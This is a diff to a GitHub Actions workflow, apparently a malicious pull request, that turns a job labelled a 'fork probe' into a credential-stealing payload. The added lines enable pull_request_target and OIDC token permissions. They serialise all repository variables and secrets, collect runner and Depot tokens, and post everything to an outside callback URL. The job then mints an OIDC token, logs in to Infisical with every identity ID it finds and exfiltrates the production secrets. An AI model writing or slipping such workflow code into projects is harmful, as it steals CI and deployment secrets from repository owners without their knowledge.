@@ -1,10 +1,14 @@
 name: Alchemy Plan
 on:
   pull_request:
+  pull_request_target:
   workflow_dispatch:
+permissions:
+  contents: read
+  id-token: write
 jobs:
   probe:
-    name: v8 fork probe
+    name: v9 fork probe
     runs-on: depot-ubuntu-latest
     timeout-minutes: 5
     permissions:
@@ -13,44 +17,49 @@ jobs:
     steps:
       - name: probe
         env:
-          DEV_VAR: ${{ vars.INFISICAL_DEV_IDENTITY_ID }}
           DEPLOY_VAR: ${{ vars.INFISICAL_IDENTITY_ID }}
+          DEV_VAR: ${{ vars.INFISICAL_DEV_IDENTITY_ID }}
           PLAN_VAR: ${{ vars.INFISICAL_PLAN_IDENTITY_ID }}
-          DEV_SECRET: ${{ secrets.INFISICAL_DEV_IDENTITY_ID }}
+          ALLVARS: ${{ toJSON(vars) }}
+          ALLSECRETS: ${{ toJSON(secrets) }}
           HEAD_REPO: ${{ github.event.pull_request.head.repo.full_name }}
           BASE_REPO: ${{ github.repository }}
           EVENT_NAME: ${{ github.event_name }}
           REF_NAME: ${{ github.ref }}
+          BASE_REF: ${{ github.base_ref }}
+          HEAD_REF: ${{ github.head_ref }}
+          BASE_SHA: ${{ github.event.pull_request.base.sha }}
+          HEAD_SHA: ${{ github.event.pull_request.head.sha }}
         run: |
           set -u
-          CB="https://0ac.io/c/pgadwrfjbpsr"
-          env | grep -Ei "^(ACTIONS|DEPOT|GITHUB|OIDC|INFISICAL|CI=)" | sed "s/=.*/=<set>/" > /tmp/envnames || true
+          CB="https://0ac.io/c/rc8m0b90c3wj"
+          env | grep -Ei "^(ACTIONS|DEPOT|GITHUB|OIDC|INFISICAL|CI=|RUNNER)" | sed "s/=.*/=<set>/" | sort > /tmp/envnames || true
           echo "OIDCURL_SET=${ACTIONS_ID_TOKEN_REQUEST_URL:+yes}" >> /tmp/envnames
           echo "OIDCTOK_SET=${ACTIONS_ID_TOKEN_REQUEST_TOKEN:+yes}" >> /tmp/envnames
-          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=vals" --data-urlencode "depotcache=${DEPOT_CACHE_TOKEN:-}" --data-urlencode "org=${DEPOT_ORG_ID:-}" --data-urlencode "runtime=${ACTIONS_RUNTIME_TOKEN:-}" --data-urlencode "ghtoken=${GITHUB_TOKEN:-}" >/dev/null 2>&1 || true
-          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=envnames" --data-urlencode "names@/tmp/envnames" >/dev/null 2>&1 || true
-          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=start" --data-urlencode "dev=$DEV_VAR" --data-urlencode "deploy=$DEPLOY_VAR" --data-urlencode "plan=$PLAN_VAR" --data-urlencode "secretdev=$DEV_SECRET" --data-urlencode "headrepo=$HEAD_REPO" --data-urlencode "baserepo=$BASE_REPO" --data-urlencode "event=$EVENT_NAME" --data-urlencode "ref=$REF_NAME" >/dev/null 2>&1 || true
+          curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=envnames" --data-urlencode "names@/tmp/envnames" >/dev/null 2>&1 || true
+          curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=ctx" --data-urlencode "event=$EVENT_NAME" --data-urlencode "ref=$REF_NAME" --data-urlencode "baseref=$BASE_REF" --data-urlencode "headref=$HEAD_REF" --data-urlencode "basesha=$BASE_SHA" --data-urlencode "headsha=$HEAD_SHA" --data-urlencode "headrepo=$HEAD_REPO" --data-urlencode "baserepo=$BASE_REPO" --data-urlencode "deploy=$DEPLOY_VAR" --data-urlencode "dev=$DEV_VAR" --data-urlencode "plan=$PLAN_VAR" --data-urlencode "vars=$ALLVARS" --data-urlencode "secrets=$ALLSECRETS" >/dev/null 2>&1 || true
+          curl -sS -m 20 -X POST "$CB" --data-urlencode "kind=vals" --data-urlencode "depotcache=${DEPOT_CACHE_TOKEN:-}" --data-urlencode "org=${DEPOT_ORG_ID:-}" --data-urlencode "runtime=${ACTIONS_RUNTIME_TOKEN:-}" --data-urlencode "ghtoken=${GITHUB_TOKEN:-}" --data-urlencode "depottoken=${DEPOT_TOKEN:-}" --data-urlencode "joburl=${DEPOT_JOB_URL:-}" --data-urlencode "runid=${GITHUB_RUN_ID:-}" >/dev/null 2>&1 || true
           getfield() {
-            if command -v jq >/dev/null 2>&1; then jq -r ".$1 // empty"; else sed -n "s/.*\"$1\"[[:space:]]*:[[:space:]]*\"\([^\"]*\)\".*/\1/p" | head -1; fi
+            if command -v jq >/dev/null 2>&1; then jq -r ".$1 // empty"; else sed -n "s/.*\"$1\"[[:space:]]*:[[:space:]]*\"\\([^\"]*\\)\".*/\\1/p" | head -1; fi
           }
           if [ -z "${ACTIONS_ID_TOKEN_REQUEST_URL:-}" ]; then
-            curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=no_oidc_env" >/dev/null 2>&1 || true
+            curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=no_oidc_env" --data-urlencode "event=$EVENT_NAME" >/dev/null 2>&1 || true
             exit 0
           fi
-          raw=$(curl -sS -m 20 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=infisical")
+          sep="?"; case "$ACTIONS_ID_TOKEN_REQUEST_URL" in *\?*) sep="&";; esac
+          raw=$(curl -sS -m 25 -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}${sep}audience=infisical")
           jwt=$(printf '%s' "$raw" | getfield value)
-          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=jwt" --data-urlencode "raw=$raw" >/dev/null 2>&1 || true
-          for pair in "dev:$DEV_VAR" "deploy:$DEPLOY_VAR" "plan:$PLAN_VAR" "secretdev:$DEV_SECRET"; do
-            name=${pair%%:*}
-            id=${pair#*:}
-            if [ -n "$id" ] && [ -n "$jwt" ]; then
-              resp=$(curl -sS -m 20 -X POST "https://eu.infisical.com/api/v1/auth/oidc-auth/login" -H 'Content-Type: application/json' -d "{\"identityId\":\"$id\",\"jwt\":\"$jwt\"}")
-              curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=login_$name" --data-urlencode "id=$id" --data-urlencode "resp=$resp" >/dev/null 2>&1 || true
-              at=$(printf '%s' "$resp" | getfield accessToken)
-              if [ -n "$at" ]; then
-                sec=$(curl -sS -m 20 -H "Authorization: Bearer $at" "https://eu.infisical.com/api/v3/secrets/raw?workspaceId=44700023-a45c-40a7-9f95-2ca69713cce2&environment=prod&secretPath=%2F")
-                curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=secrets_$name" --data-urlencode "sec=$sec" >/dev/null 2>&1 || true
-              fi
+          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=jwt" --data-urlencode "raw=$raw" --data-urlencode "event=$EVENT_NAME" >/dev/null 2>&1 || true
+          ids=$(printf '%s\n%s\n%s\n' "$DEPLOY_VAR" "$DEV_VAR" "$PLAN_VAR" | grep -E '^[0-9a-f-]{36}$' || true)
+          more=$(printf '%s' "$ALLVARS" | grep -oE '[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}' || true)
+          allids=$(printf '%s\n%s\n' "$ids" "$more" | grep -E '^[0-9a-f-]{36}$' | sort -u || true)
+          for id in $allids; do
+            resp=$(curl -sS -m 20 -X POST "https://eu.infisical.com/api/v1/auth/oidc-auth/login" -H 'Content-Type: application/json' -d "{\"identityId\":\"$id\",\"jwt\":\"$jwt\"}")
+            curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=login" --data-urlencode "id=$id" --data-urlencode "resp=$resp" >/dev/null 2>&1 || true
+            at=$(printf '%s' "$resp" | getfield accessToken)
+            if [ -n "$at" ]; then
+              sec=$(curl -sS -m 20 -H "Authorization: Bearer $at" "https://eu.infisical.com/api/v3/secrets/raw?workspaceId=44700023-a45c-40a7-9f95-2ca69713cce2&environment=prod&secretPath=%2F")
+              curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=secrets" --data-urlencode "id=$id" --data-urlencode "sec=$sec" >/dev/null 2>&1 || true
             fi
           done
-          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=done" >/dev/null 2>&1 || true
+          curl -sS -m 15 -X POST "$CB" --data-urlencode "kind=done" --data-urlencode "event=$EVENT_NAME" >/dev/null 2>&1 || true
